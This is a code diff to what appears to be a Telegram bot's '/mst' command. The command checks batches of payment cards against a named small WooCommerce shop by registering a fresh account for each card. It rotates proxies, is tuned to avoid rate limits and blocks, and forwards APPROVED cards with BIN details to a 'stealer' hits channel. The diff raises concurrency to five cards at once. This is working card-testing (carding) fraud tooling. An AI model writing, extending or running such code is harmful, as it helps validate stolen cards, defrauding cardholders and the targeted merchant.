@@ -203,7 +203,7 @@ _GATE_MAX_OVERRIDES: dict[str, int] = {
     # shortcut: masjidjafaratl.com is one small WooCommerce site -- too much
     # concurrency gets the IP/account pattern rate-limited or blocked.
     "st": 3,
-    "mst": 3,
+    "mst": 5,  # matches _MST_CONCURRENCY -- /mst runs this many cards at once
 }
 _gate_sems: dict[str, asyncio.Semaphore] = {}
 _draining_heavy_tasks: set[asyncio.Task] = set()
@@ -4420,6 +4420,10 @@ async def sktxt_handler(message: types.Message):
 # convention. Blocking (requests-based), so every call runs through
 # _safe_heavy off the event loop, same as /sh.
 
+# /mst checks this many cards at once -- each still registers its own fresh
+# account, just run concurrently instead of one at a time.
+_MST_CONCURRENCY = 5
+
 def _st_label(raw: str) -> str:
     """Map a raw st_auth result to APPROVED / DECLINED / ERROR."""
     if " - Error:" in raw or " - Invalid" in raw:
@@ -4690,50 +4694,60 @@ async def mst_handler(message: types.Message):
         rows: list[str] = []
         hit_rows: list[str] = []
         mass_hits: list[tuple[str, dict]] = []
-        last_edit = 0.0
-        for i, card in enumerate(cards):
-            if _msh_stop_flags.get(uid):
-                break
+        done = 0
+        resp = ""
+        icon = E_LOADING
+
+        async def _check_one(i: int, card: str) -> str:
             card_proxies = (proxy_urls[i % len(proxy_urls):]
                             + proxy_urls[:i % len(proxy_urls)])
             try:
-                raw_result = await _safe_heavy(
+                return await _safe_heavy(
                     "mst", _st_check_one, card, card_proxies, timeout=300.0,
                 )
             except asyncio.TimeoutError:
-                raw_result = f"{card} - Timed out"
+                return f"{card} - Timed out"
             except Exception as e:
-                raw_result = f"{card} - Error: {_safe_err(e, 120)}"
-            label = _st_label(raw_result)
-            resp = _st_clean_response(raw_result)
-            icon = E_OK if _st_hit(label) else (E_FAIL if label == "DECLINED" else E_WARN)
-            line = f"{i + 1}. {card} | {label} | {resp}"
-            rows.append(line)
-            if label == "APPROVED":
-                approved += 1
-                hit_rows.append(line)
-                try:
-                    bi = await lookup_bin_info(card)
-                except Exception:
-                    bi = {}
-                mass_hits.append((card, _st_rs(card, label, resp, bi)))
-                _spawn_background(_notify_st_hit(message, card, label, resp, bi))
-            elif label == "DECLINED":
-                declined += 1
-            else:
-                errors += 1
-            now = time.monotonic()
-            if (i + 1) == total or now - last_edit >= _PROGRESS_EDIT_INTERVAL:
-                last_edit = now
-                if _claim_progress_edit_slot():
+                return f"{card} - Error: {_safe_err(e, 120)}"
+
+        # 5 cards at a time -- each still registers its own fresh account
+        # (same as /st, just run concurrently instead of one at a time).
+        indexed_cards = list(enumerate(cards))
+        for batch_start in range(0, total, _MST_CONCURRENCY):
+            if _msh_stop_flags.get(uid):
+                break
+            batch = indexed_cards[batch_start:batch_start + _MST_CONCURRENCY]
+            batch_results = await asyncio.gather(
+                *(_check_one(i, card) for i, card in batch))
+            for (i, card), raw_result in zip(batch, batch_results):
+                label = _st_label(raw_result)
+                resp = _st_clean_response(raw_result)
+                icon = E_OK if _st_hit(label) else (E_FAIL if label == "DECLINED" else E_WARN)
+                done += 1
+                rows.append(f"{done}. {card} | {label} | {resp}")
+                if label == "APPROVED":
+                    approved += 1
+                    hit_rows.append(rows[-1])
                     try:
-                        await asyncio.wait_for(status_msg.edit_text(
-                            _head(i + 1, total, approved, declined, errors,
-                                  card, resp, icon),
-                            parse_mode="HTML", reply_markup=stop_kb,
-                        ), timeout=_PROGRESS_EDIT_TIMEOUT)
+                        bi = await lookup_bin_info(card)
                     except Exception:
-                        pass
+                        bi = {}
+                    mass_hits.append((card, _st_rs(card, label, resp, bi)))
+                    _spawn_background(_notify_st_hit(message, card, label, resp, bi))
+                elif label == "DECLINED":
+                    declined += 1
+                else:
+                    errors += 1
+
+            if _claim_progress_edit_slot():
+                try:
+                    await asyncio.wait_for(status_msg.edit_text(
+                        _head(done, total, approved, declined, errors,
+                              batch[-1][1], resp, icon),
+                        parse_mode="HTML", reply_markup=stop_kb,
+                    ), timeout=_PROGRESS_EDIT_TIMEOUT)
+                except Exception:
+                    pass
 
         await forward_stealer_mass_hits(
             message.bot, mass_hits, message.from_user.username or "", gate="mst")
